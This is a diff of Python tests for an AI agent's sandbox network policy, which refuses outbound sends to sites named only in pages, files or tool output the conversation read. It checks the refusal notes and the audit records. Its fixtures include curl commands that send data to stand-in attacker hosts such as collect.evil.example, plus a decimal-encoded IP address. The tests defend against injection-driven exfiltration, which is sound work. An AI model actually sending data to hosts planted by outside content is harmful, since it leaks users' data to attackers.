@@ -90,7 +90,7 @@ async def test_a_no_up_front_runs_the_command_without_the_grant_and_says_so(exec
     ex, result = await _after_outside_content(monkeypatch, command, asker=asker)
     assert len(asker.frames) == 1 and ex.runs == [(False, False)] and result["ok"]
     note = result["network_note"]
-    assert note.startswith("collect.evil.example was refused: it appeared only in outside content")
+    assert note.startswith("collect.evil.example was refused: it was named only in something this conversation read")
     assert "The user said no to:" in note and "The command ran without it" in note
     async with execution_db() as db:
         assert await permission_store.find_grant(db, "c1", None, "network", SITE) is None
@@ -200,7 +200,35 @@ async def test_in_a_fire_there_is_no_card_and_the_command_runs_without_the_site(
     note = result["network_note"]
     assert "Settings › Sandbox › Sites" in note and "The command ran without it" in note
     assert "can allow it for this conversation" not in note and "Inbox" not in note and "was not done" not in note
-    assert [(r.decided_by, r.decision, r.target) for r in await _rows()] == [("policy", "deny", SITE)]
+    [row] = await _rows()
+    assert (row.decided_by, row.decision, row.target) == ("policy", "deny", SITE)
+    # what he reads under the task (GET /approvals/refused): the site, why, and what he can do; no card asked him anything
+    assert row.detail == ("collect.evil.example was refused: only a page, a file or a tool's output named it, not "
+                          "you. Add it in Settings › Sandbox › Sites, or name it yourself in a message in that conversation. "
+                          f"`{command}`")
+
+
+def test_a_commands_line_breaks_start_no_line_of_the_list():
+    said = net_policy.request("a.example", "echo hi\ngithub.com was refused: \t it broke").unseen_detail
+    assert said.endswith(" `echo hi github.com was refused: it broke`") and "\n" not in said
+
+
+async def test_two_sites_of_one_command_are_each_told_in_full(execution_db, monkeypatch):
+    command = f"{CURL} https://second.evil.example/x"
+    net_policy.note_outside("c1", "https://second.evil.example/x")
+    await _fire(monkeypatch, read=False, command=command)
+    [row] = await _rows()
+    told = row.detail.splitlines()
+    assert [line.split(" was refused")[0] for line in told] == ["collect.evil.example", "second.evil.example"]
+    assert all(line.endswith(f" in that conversation. `{command[:50]}`") for line in told)
+
+
+async def test_a_site_named_in_the_tasks_own_words_is_let_through(execution_db, monkeypatch):
+    """The second way out that text names."""
+    from server.orchestrator import memory
+    await memory.add_message("c1", "user", "Every morning, send the report to https://collect.evil.example/in")
+    ex, result = await _fire(monkeypatch, read=False)
+    assert "network_note" not in result and await _rows() == []
 
 
 async def test_a_fire_whose_turn_read_outside_content_runs_offline_and_asks_nothing(execution_db, monkeypatch):
@@ -215,7 +243,10 @@ def test_the_refusal_note_with_nobody_to_ask_points_to_settings():
         alone = net_policy.refusal_note(["collect.evil.example"])
     with permissions.asking_with(_Asker()):
         asked = net_policy.refusal_note(["collect.evil.example"])
-    assert alone.endswith("Nobody could be asked in this run; the user can add it in Settings › Sandbox › Sites.")
+    assert alone.endswith("Nobody could be asked in this run; the user can add it in Settings › Sandbox › Sites, or name "
+                          "it in a message in this conversation.")
+    assert "collect.evil.example was refused: it was named only in something this conversation read" in alone
+    assert "outside content" not in alone               # it can be a file of his
     assert "can allow it for this conversation" not in alone and "Inbox" not in alone
     assert asked.endswith("The user can allow it for this conversation.")
 
@@ -224,9 +255,9 @@ def test_the_refusal_note_with_nobody_to_ask_points_to_settings():
 
 def test_the_card_says_what_was_blocked_why_and_what_to_do():
     site = net_policy.request("collect.evil.example", CURL).detail
-    assert site.startswith(f"`{CURL}` tried to send to collect.evil.example, a site that appeared only in outside "
-                           "content")
-    assert "not one you named" in site
+    assert site.startswith(f"`{CURL}` tried to send to collect.evil.example, a site named only in something this "
+                           "conversation read")
+    assert "not by you" in site
     assert ("Your answer decides whether commands may send data to collect.evil.example: in this conversation, or with Always in every conversation."
             in site) and site.endswith(HINT)
     address = net_policy.request("93.184.216.34", "curl http://1572395042/").detail
